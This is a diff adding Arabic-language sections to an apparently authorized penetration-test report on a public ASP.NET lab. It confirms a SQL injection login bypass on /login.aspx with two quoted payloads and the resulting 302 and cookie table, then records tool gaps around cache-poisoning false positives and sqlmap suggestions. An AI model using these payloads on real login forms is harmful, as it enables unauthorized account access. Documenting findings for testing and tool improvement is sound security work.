@@ -230,3 +230,70 @@ create-account`) — قاعدة عامة، مطبقة على الـaction وعل
 
 مستبعدين من السكان، والفحص الدوري مستمر (DNS + TCP 80/443 + محاولات
 متكررة). آخر فحص في الجولة دي: **الموقعين مش بيردّوا**.
+
+---
+
+# الجزء الثالث — D5: الـmutations (بإذن الـlead)
+
+## ثغرة سادسة مؤكدة — SQL injection في `/login.aspx` (تجاوز مصادقة)
+
+**الـpayloads (اثنين مستقلين، غير مدمّرين، صفر DDL/DML):**
+- `tbUsername = admin'-- -`
+- `tbUsername = admin' OR '1'='1'-- -`
+
+**النتيجة (بدون تتبّع redirect، عشان الـSet-Cookie الوسيط يبان):**
+
+| المحاولة | status | Location | cookies |
+|---|---|---|---|
+| control: `admin` / `wrongpass` | 200 | — | `ASP.NET_SessionId` |
+| control: `adminx` / `x` | 200 | — | `ASP.NET_SessionId` |
+| **payload: `admin'-- -`** | **302** | **`/Default.aspx`** | `ASP.NET_SessionId`, **`frmLogin`** |
+| **payload: `admin' OR '1'='1'-- -`** | **302** | **`/Default.aspx`** | `ASP.NET_SessionId`, **`frmLogin`** |
+
+الضوابط الاتنين بيرجّعوا 200 بدون Location؛ الـpayloads الاتنين بيرجّعوا **302
+مع كوكي مصادقة**. ده **تجاوز مصادقة عبر SQL injection**، مؤكد بـ4 محاولات
+(2 payload × ضابطين).
+
+**ملاحظة على الأمان:** الـpayloads بتقفل شرط الباسورد بـcomment — مفيش
+`DROP`/`INSERT`/`UPDATE`، ومفيش أي تعديل على قاعدة البيانات.
+
+## Signup SQLi — **مش مؤكد** (مش هتتحسب)
+
+`tbUsername = udjat'` مقابل ضابط عشوائي: الاتنين **200 بدون Location**،
+والفرق 5 بايت (الاسم بينعكس في الصفحة). مفيش 302 ومفيش أي marker لخطأ SQL.
+الاستنتاج الأمين: **مش مؤكد** — مش هعدّها ثغرة.
+
+## Stored XSS canary — **ما اتعملش، عن قصد**
+
+الـsink (`Comments.aspx` / `tbComment`) **مؤكد بالفعل** في الجولة السابقة
+بـpayload موجود أصلاً ونُفّذ في متصفح. إضافة canary جديد مش هتضيف دليل،
+وهتكتب محتوى في لاب عام. القرار: **مش مستحق** — والسبب مسجّل بدل ما يتنفّذ
+بصمت.
+
+---
+
+# الجزء الرابع — الفجوات الجديدة من الجولة دي
+
+## G-21 — `cache-poisoning-probe` بيطابق على "الموقع حي"
+بيتطابق بـ`live` + `host` + `cache-control` + `2xx` — أي حاجة تقريبًا.
+الشرط الحقيقي (unkeyed reflection في رد قابل للتخزين المشترك) مش متحقّق.
+**FP مؤكد** على testaspnet (§D4).
+
+## G-22 — `arjun` مش متثبّت على Kali → السكان `partial`
+بعد إصلاح G-20، سبب `partial` بقى: `BUDGET BLOCKED: adapter has no
+enforceable shared per-request transport; coverage incomplete (note: arjun
+is not on PATH either)`. يعني `param_discovery` بيشتغل بالـminer المدمج
+بدل arjun. **مش عيب كود** — بيئة ناقصة. محتاج `pip install arjun` على Kali.
+
+## G-23 — الأداة بتشوف login form كسطح throttle، مش كسطح injection
+الأداة اقترحت `login-throttle-probe` على `/login.aspx` — صح — لكن
+**مقترحتش `sqlmap-injection-probe`** على نفس الحقل، مع إن الثغرة مؤكدة
+(id/username بيوصل لاستعلام).
+
+**السبب:** الـbridge بيستثني حقول الاعتماد من candidates الـinjection،
+والـquote-signal path بيشتغل على query params بس (الـcrawler مش بيعمل POST).
+
+**التوصية (محتاجة قرار):** إضافة الاقتراح **بدون probe تلقائي** — الـtool
+يقترح sqlmap على حقل الاعتماد، والمشغّل يوافق. التكلفة: **كل فورم login
+في أي هدف هياخد اقتراح sqlmap** — ضوضاء محتملة على كل هدف. عشان كده
+مسجّلة كقرار مش كإصلاح.
